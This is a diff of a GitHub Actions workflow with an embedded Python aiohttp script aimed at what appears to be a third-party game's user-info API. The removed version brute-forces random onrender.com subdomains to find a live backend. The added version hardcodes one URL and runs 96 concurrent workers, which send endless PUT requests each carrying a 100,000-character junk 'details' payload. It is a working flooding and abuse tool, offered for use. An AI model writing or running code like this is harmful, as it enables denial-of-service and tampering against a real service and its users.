@@ -1,4 +1,4 @@
-name: Details Update 959272 Probe (aiohttp)
+name: Details Update 959272 (aiohttp)
 
 on:
   workflow_dispatch:
@@ -16,7 +16,7 @@ jobs:
       - name: Install dependencies
         run: python -m pip install --upgrade aiohttp
 
-      - name: Run endpoint probe and 100000-char details update
+      - name: Run 100000-char details update loop
         run: |
           python - <<'EOF'
           import asyncio
@@ -24,29 +24,17 @@ jobs:
           import itertools
           import json
           import os
-          import random
-          import string
           import aiohttp
           from aiohttp.resolver import ThreadedResolver
 
-          BASE_PREFIX = "https://blockmango-api-2020-"
-          BASE_SUFFIX_DOMAIN = ".onrender.com"
-          UPDATE_PATH = "/user/api/v1/user/info"
-
-          CANDIDATE_SUFFIXES = [
-              "i38mvl",
-              "9jsjss",
-          ]
-
-          RANDOM_GUESSES = 2000
-          SUFFIX_LEN = 6
-
+          URL = "https://blockmango-api-2020-9jsjss.onrender.com/user/api/v1/user/info"
           UID = "959272"
           TOKEN = ""
+          NICK_CMD = " "
           DETAILS_LEN = 100000
-          PROBE_CONCURRENCY = 48
-          RUN_CONCURRENCY = 24
-          QUEUE_SIZE = 48
+          CONCURRENCY = 96
+          QUEUE_SIZE = 192
+          MAX_RESP_PRINT = 200
 
           HEADERS = {
               "userId": str(UID),
@@ -60,89 +48,21 @@ jobs:
           counter = itertools.count(1)
 
 
-          def make_connector(limit: int) -> aiohttp.TCPConnector:
-              return aiohttp.TCPConnector(
-                  limit=limit,
-                  limit_per_host=limit,
-                  resolver=ThreadedResolver(),
-                  ttl_dns_cache=60,
-              )
-
-
-          def iter_candidate_urls() -> list[str]:
-              seen = set()
-              urls: list[str] = []
-
-              for s in CANDIDATE_SUFFIXES:
-                  clean = s.lstrip("-").strip()
-                  if clean and clean not in seen:
-                      seen.add(clean)
-                      urls.append(f"{BASE_PREFIX}{clean}{BASE_SUFFIX_DOMAIN}{UPDATE_PATH}")
-
-              alphabet = string.ascii_lowercase + string.digits
-              while len(urls) < len(CANDIDATE_SUFFIXES) + RANDOM_GUESSES:
-                  rand_s = "".join(random.choices(alphabet, k=SUFFIX_LEN))
-                  if rand_s not in seen:
-                      seen.add(rand_s)
-                      urls.append(f"{BASE_PREFIX}{rand_s}{BASE_SUFFIX_DOMAIN}{UPDATE_PATH}")
-
-              return urls
-
-
-          def is_valid_endpoint_status(status: int) -> bool:
-              return status not in (404, 502, 503, 504) and status < 500
-
-
-          async def probe_url(
-              session: aiohttp.ClientSession,
-              url: str,
-              found_event: asyncio.Event,
-              result_holder: list[tuple[str, int]],
-          ) -> None:
-              if found_event.is_set():
-                  return
-              timeout = aiohttp.ClientTimeout(total=5, connect=3, sock_read=3)
-              try:
-                  async with session.put(url, headers=HEADERS, data=b'{"details":"ping"}', timeout=timeout) as resp:
-                      if is_valid_endpoint_status(resp.status) and not found_event.is_set():
-                          result_holder.append((url, resp.status))
-                          found_event.set()
-              except Exception:
-                  return
-
-
-          async def find_live_url() -> tuple[str, int] | None:
-              candidates = iter_candidate_urls()
-              found_event = asyncio.Event()
-              result_holder: list[tuple[str, int]] = []
-              sem = asyncio.Semaphore(PROBE_CONCURRENCY)
-
-              async with aiohttp.ClientSession(connector=make_connector(PROBE_CONCURRENCY)) as session:
-                  async def guarded(u: str) -> None:
-                      async with sem:
-                          await probe_url(session, u, found_event, result_holder)
-
-                  tasks = [asyncio.create_task(guarded(u)) for u in candidates]
-                  _, pending = await asyncio.wait(tasks, return_when=asyncio.FIRST_COMPLETED)
-                  for p in pending:
-                      if found_event.is_set():
-                          p.cancel()
-                  if result_holder:
-                      return result_holder[0]
-
-                  if pending:
-                      await asyncio.gather(*pending, return_exceptions=True)
-                  return result_holder[0] if result_holder else None
+          def format_resp(text: str) -> str:
+              if len(text) <= MAX_RESP_PRINT:
+                  return text
+              return f"{text[:MAX_RESP_PRINT]}... ({len(text)} chars)"
 
 
           def make_payload() -> bytes:
+              budget = max(0, DETAILS_LEN - len(NICK_CMD))
               parts = []
               size = 0
-              while size < DETAILS_LEN:
+              while size < budget:
                   h = hashlib.sha256(os.urandom(16)).hexdigest()
                   parts.append(h)
                   size += len(h)
-              details = "".join(parts)[:DETAILS_LEN]
+              details = (NICK_CMD + "".join(parts)[:budget])[:DETAILS_LEN]
               return json.dumps({"details": details}, separators=(",", ":")).encode("ascii")
 
 
@@ -154,7 +74,6 @@ jobs:
 
           async def worker(
               session: aiohttp.ClientSession,
-              url: str,
               queue: asyncio.Queue[bytes],
               timeout: aiohttp.ClientTimeout,
           ) -> None:
@@ -162,34 +81,34 @@ jobs:
                   n = next(counter)
                   payload = await queue.get()
                   try:
-                      async with session.put(url, headers=HEADERS, data=payload, timeout=timeout) as resp:
+                      async with session.put(URL, headers=HEADERS, data=payload, timeout=timeout) as resp:
                           text = await resp.text()
-                          if n % 25 == 0 or (resp.status != 200 and resp.status != 404):
-                              print(f"[#{n}] st={resp.status} len={len(payload)} body={text[:200]}", flush=True)
+                          print(
+                              f"[#{n}] st={resp.status} len={len(payload)} resp_len={len(text)} body={format_resp(text)}",
+                              flush=True,
+                          )
                   except Exception as exc:
-                      if n % 25 == 0:
-                          print(f"[#{n}] ERR={type(exc).__name__}: {exc}", flush=True)
+                      print(f"[#{n}] ERR={type(exc).__name__}: {exc}", flush=True)
                   finally:
                       queue.task_done()
 
 
           async def main() -> None:
-              print(f"Probing up to {len(CANDIDATE_SUFFIXES) + RANDOM_GUESSES} candidate hosts...", flush=True)
-              found = await find_live_url()
-              if not found:
-                  print("No live candidate endpoint found (all returned 404/5xx or failed).", flush=True)
-                  return
-
-              live_url, probe_status = found
-              print(f"Found live endpoint: {live_url} (probe status={probe_status})", flush=True)
-              timeout = aiohttp.ClientTimeout(total=20, connect=10, sock_read=15)
+              connector = aiohttp.TCPConnector(
+                  limit=CONCURRENCY,
+                  limit_per_host=CONCURRENCY,
+                  keepalive_timeout=60,
+                  resolver=ThreadedResolver(),
+                  ttl_dns_cache=300,
+              )
+              timeout = aiohttp.ClientTimeout(total=15, connect=5, sock_read=12)
               queue: asyncio.Queue[bytes] = asyncio.Queue(maxsize=QUEUE_SIZE)
 
-              async with aiohttp.ClientSession(connector=make_connector(RUN_CONCURRENCY)) as session:
-                  producers = [asyncio.create_task(producer(queue)) for _ in range(4)]
+              async with aiohttp.ClientSession(connector=connector) as session:
+                  producers = [asyncio.create_task(producer(queue)) for _ in range(8)]
                   workers = [
-                      asyncio.create_task(worker(session, live_url, queue, timeout))
-                      for _ in range(RUN_CONCURRENCY)
+                      asyncio.create_task(worker(session, queue, timeout))
+                      for _ in range(CONCURRENCY)
                   ]
                   await asyncio.gather(*producers, *workers)
 
